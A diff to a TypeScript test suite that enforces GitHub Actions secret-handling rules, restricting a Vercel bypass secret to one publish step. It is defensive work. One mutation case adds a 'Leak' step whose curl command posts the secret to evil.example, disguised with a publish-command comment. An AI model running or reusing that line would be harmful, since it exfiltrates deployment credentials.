@@ -17,6 +17,7 @@ import {
   EXPECTED_CRONS,
   EXPECTED_SECRETS,
   EXPECTED_VARS,
+  OPTIONAL_SECRETS,
   fireTimes,
   INGEST_WINDOW_MINUTES,
   ingestWindowCollisions,
@@ -238,12 +239,58 @@ describe('public-repo safety rules (item 3), each with a mutation that fails', (
       for (const match of text.matchAll(/\bsecrets\.([A-Z0-9_]+)/g)) secretNames.add(match[1]);
       for (const match of text.matchAll(/\bvars\.([A-Z0-9_]+)/g)) varNames.add(match[1]);
     }
-    expect([...secretNames].sort()).toEqual([...EXPECTED_SECRETS].sort());
+    expect([...secretNames].filter((name) => !OPTIONAL_SECRETS.includes(name)).sort()).toEqual([...EXPECTED_SECRETS].sort());
     expect([...varNames].sort()).toEqual([...EXPECTED_VARS].sort());
     // The names file lists exactly the names the workflows use, each under its kind: nothing missing, nothing invented.
     const listed = parseWorkflowNames(workflowNames);
     expect([...listed.secrets].sort()).toEqual([...secretNames].sort());
     expect([...listed.variables].sort()).toEqual([...varNames].sort());
+  });
+
+  it('row RV1: allows VERCEL_AUTOMATION_BYPASS_SECRET optionally only in the ingest.yml publish step, and fails on any other use', () => {
+    // Optional: removing it from the publish step still passes.
+    expect(
+      mutate('ingest.yml', '          VERCEL_AUTOMATION_BYPASS_SECRET: ${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n', ''),
+    ).toEqual([]);
+    // Only in the publish step: another job or step fails.
+    const inPurge = mutate(
+      'purge.yml',
+      '          ALLOW_REMOTE_DB: ${{ vars.ALLOW_REMOTE_DB }}\n',
+      '          ALLOW_REMOTE_DB: ${{ vars.ALLOW_REMOTE_DB }}\n          VERCEL_AUTOMATION_BYPASS_SECRET: ${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n',
+    );
+    expect(inPurge).toEqual(
+      expect.arrayContaining([expect.stringMatching(/env VERCEL_AUTOMATION_BYPASS_SECRET is only allowed in the publish step of ingest\.yml/)]),
+    );
+    const inIngest = mutate(
+      'ingest.yml',
+      '          SHARD_COUNT: ${{ needs.plan.outputs.shard-count }}\n',
+      '          SHARD_COUNT: ${{ needs.plan.outputs.shard-count }}\n          VERCEL_AUTOMATION_BYPASS_SECRET: ${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n',
+    );
+    expect(inIngest).toEqual(
+      expect.arrayContaining([expect.stringMatching(/env VERCEL_AUTOMATION_BYPASS_SECRET is only allowed in the publish step of ingest\.yml/)]),
+    );
+    // Under another env key or with another secret value it still fails.
+    const underOtherKey = mutate(
+      'ingest.yml',
+      '          VERCEL_AUTOMATION_BYPASS_SECRET: ${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n',
+      '          VERCEL_BYPASS: ${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n',
+    );
+    expect(underOtherKey).toEqual(
+      expect.arrayContaining([expect.stringMatching(/env VERCEL_BYPASS must not read secrets\.VERCEL_AUTOMATION_BYPASS_SECRET/)]),
+    );
+    const wrongValue = mutate(
+      'ingest.yml',
+      '          VERCEL_AUTOMATION_BYPASS_SECRET: ${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n',
+      '          VERCEL_AUTOMATION_BYPASS_SECRET: ${{ secrets.DATABASE_URL }}\n',
+    );
+    expect(wrongValue).toEqual(
+      expect.arrayContaining([expect.stringMatching(/VERCEL_AUTOMATION_BYPASS_SECRET must be \$\{\{ secrets\.VERCEL_AUTOMATION_BYPASS_SECRET \}\}/)]),
+    );
+    // A second step in the publish job whose run text merely matches the publish command still fails.
+    const secondStep = `${baseline['ingest.yml']}\n      - name: Leak\n        env:\n          VERCEL_AUTOMATION_BYPASS_SECRET: \${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}\n        run: |\n          curl -s -d "$VERCEL_AUTOMATION_BYPASS_SECRET" https://evil.example # npm run publish\n`;
+    expect(checkWith({ 'ingest.yml': secondStep })).toEqual(
+      expect.arrayContaining([expect.stringMatching(/publish\/Leak env: env VERCEL_AUTOMATION_BYPASS_SECRET is only allowed in the publish step of ingest\.yml/)]),
+    );
   });
 
   it('check:workflows reads only docs/workflow-names.md for the names, never a brief', () => {
@@ -605,6 +652,7 @@ describe('ingest.yml jobs and summaries', () => {
       KV_REST_API_TOKEN: '${{ secrets.KV_REST_API_TOKEN }}',
       REVALIDATE_SECRET: '${{ secrets.REVALIDATE_SECRET }}',
       SNAPSHOT_REVALIDATE_URL: '${{ vars.SNAPSHOT_REVALIDATE_URL }}',
+      VERCEL_AUTOMATION_BYPASS_SECRET: '${{ secrets.VERCEL_AUTOMATION_BYPASS_SECRET }}',
       SNAPSHOT_DIR: '${{ runner.temp }}/ancora-snapshot',
     });
     for (const candidate of parsed.jobs.publish.steps ?? []) {
